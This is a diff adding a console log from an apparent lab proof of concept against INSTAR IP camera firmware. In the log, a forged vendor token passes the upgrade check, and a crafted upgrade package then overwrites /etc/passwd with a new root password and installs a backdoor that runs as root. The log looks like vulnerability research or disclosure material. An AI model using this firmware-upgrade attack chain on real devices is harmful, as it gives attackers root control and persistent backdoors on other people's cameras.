@@ -1,0 +1,59 @@
+[    0.013001] CPU0: Spectre v2: firmware did not set auxiliary control register IBE bit, system vulnerable
+[    0.057052] /cpus/cpu@0 missing clock-frequency property
+Linux INSTAR-LAB 6.1.0-50-armmp #1 SMP Debian 6.1.176-1 (2026-07-02) armv7l GNU/Linux
+[lab] guest mode poc; uid=0
+-rw-r--r--    1 root     root            30 Dec 28 21:25 /etc/passwd
+-rwxr-xr-x    1 root     root          1543 Dec 28 21:25 /mnt/mtd/ipc/allexit.sh
+-rwxr-xr-x    1 root     root          4888 Dec 28 21:25 /mnt/mtd/ipc/upgrade
+[lab] ---- 1. vendor token check: verify(type=0x1002, token) called through the entry-point stub ----
+upload: verify vendor(SE) succeed.
+[lab] ipc_server.vfy.vendor -> exit=0
+upload: verify vendor(PWN) succeed.
+[lab] ipc_server.vfy.forged -> exit=0
+upload: verify flag(0x46567869) error!
+[lab] ipc_server.vfy.badflag -> exit=255
+[lab] ---- 2. stage the crafted package where upgrade.cgi stores it, then run the vendor installer ----
+-rw-r--r--    1 root     root           637 Dec 28 21:27 /mnt/mtd/ipc/tmpfs/upgrade.zip
+[lab] last 128 bytes of the staged package == forged token
+[lab] before install: /etc/passwd and /mnt/mtd/ipc/lab-backdoor
+root:x:0:0:root:/root:/bin/sh
+ls: /mnt/mtd/ipc/lab-backdoor: No such file or directory
+e8c559cfc60f5349b5748cd803fb1d2ac45e3d908b98ab0987d0b616741ca49d  /mnt/mtd/ipc/upgrade
+[lab] ipc_server worker thread (0x2962c): cp -f /mnt/mtd/ipc/upgrade tmpfs/upgrade; system(tmpfs/upgrade)
+e8c559cfc60f5349b5748cd803fb1d2ac45e3d908b98ab0987d0b616741ca49d  /mnt/mtd/ipc/tmpfs/upgrade
+killall: ipc_server: no process killed
+killall: adsl_cron.sh: no process killed
+sh: can't kill pid 103: No such process
+sh: can't kill pid 107: No such process
+sh: can't kill pid 111: No such process
+sh: can't kill pid 115: No such process
+sh: can't kill pid 119: No such process
+sh: can't kill pid 123: No such process
+sh: can't kill pid 127: No such process
+sh: can't kill pid 131: No such process
+sh: can't kill pid 135: No such process
+sh: can't kill pid 139: No such process
+sh: can't kill pid 143: No such process
+sh: can't kill pid 147: No such process
+sh: can't kill pid 151: No such process
+sh: can't kill pid 155: No such process
+sh: can't kill pid 159: No such process
+cat: can't open '/mnt/mtd/ipc/conf/config_platform.ini': No such file or directory
+rm: can't remove '/mnt/mtd/ipc/tmpfs/*.jpg': No such file or directory
+rm: can't remove '/mnt/mtd/ipc/tmpfs/*.avi': No such file or directory
+rm: can't remove '/mnt/mtd/ipc/tmpfs/*.264': No such file or directory
+mv /mnt/mtd/ipc/web /mnt/mtd/ipc/tmpfs/
+upgrade: unzip -o /mnt/mtd/ipc/tmpfs/upgrade.zip -d /
+Archive:  /mnt/mtd/ipc/tmpfs/upgrade.zip
+  inflating: etc/passwd
+  inflating: mnt/mtd/ipc/web/web.ini
+  inflating: mnt/mtd/ipc/lab-backdoor
+!!!===feeddog_proc() exit===!!!
+[lab] upgrade -> exit=0
+[lab] after install: files written from the crafted package
+root:labpwn:0:0:root:/root:/bin/sh
+-rwx--x--x    1 root     root            72 Dec 28 21:27 /mnt/mtd/ipc/lab-backdoor
+-rwx--x--x    1 root     root            38 Dec 28 21:27 /mnt/mtd/ipc/web/web.ini
+lab-backdoor: running with uid 0 on INSTAR-LAB
+[lab] poc done
+[   23.793017] reboot: Power down
